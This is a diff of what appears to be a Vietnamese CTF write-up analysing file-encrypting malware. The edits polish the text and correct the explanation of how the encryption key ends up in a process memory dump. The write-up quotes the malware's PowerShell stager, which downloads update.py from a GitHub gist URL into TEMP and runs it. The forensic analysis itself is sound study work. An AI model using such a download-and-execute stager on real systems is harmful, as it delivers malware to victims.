@@ -38,15 +38,16 @@ Sử dụng cyberchef để giải mã, ta tìm được script của mã độc
 
 ![](./assets/20261213193348.png)
 
-'''
+''' python
 $url = 'https://gist.githubusercontent.com/erin2483921/b088f0ed0f7e366f76565290fb7576de/raw/update.py'
 $outputPath = Join-Path $env:TEMP 'update.py'
+
 Invoke-WebRequest -Uri $url -OutFile $outputPath
 & py -3 $outputPath
 
 '''
 
-Script content:
+Nội dung của script:
 
 ```python
 
@@ -126,7 +127,7 @@ if __name__=="__main__":
 
   
 
-Script này sử dụng hàm decrypt với KEY để mã hóa các file của người dùng
+Script này sử dụng hàm encrypt với KEY để mã hóa các file của người dùng
 
 phân tích hàm decrypt:
 
@@ -167,9 +168,7 @@ c_off+=e_size
 ```
 
   
-
-nghĩa là script tạo 1 blob gồm f_bytes + KEY + marker và thêm nó vào khối dữ liệu đó
-đề cho 1 file python dump nên khi người dùng chạy script này thì sinh ra file dump đó
+nghĩa là script lưu toàn bộ blob gồm f_bytes + KEY + marke vào vùng nhớ cấp phát bằng VirtualAlloc, và phần này sẽ nằm bên trong file python.exe.dump.
 để tìm KEY, nhận thấy rằng blob mà script viết vào khối dữ liệu sẽ gồm tên file + một số byte 00 và KEY và marker
 
 mà marker là `'\xAA\xBB\xCC\xDD\xEE\xFF\x11\x22'`
